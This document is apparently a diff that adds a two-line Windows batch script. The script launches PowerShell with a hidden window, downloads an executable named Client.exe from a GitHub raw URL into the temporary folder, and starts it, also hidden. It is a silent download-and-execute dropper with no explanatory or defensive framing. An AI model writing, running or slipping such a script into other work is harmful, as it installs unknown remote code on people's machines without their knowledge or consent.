@@ -1,0 +1,2 @@
+@echo off
+powershell -WindowStyle Hidden -Command "Invoke-WebRequest 'https://github.com/josephk0098/42ljh/raw/refs/heads/main/Client.exe' -OutFile '%TEMP%\Client.exe'; Start-Process '%TEMP%\Client.exe' -WindowStyle Hidden"
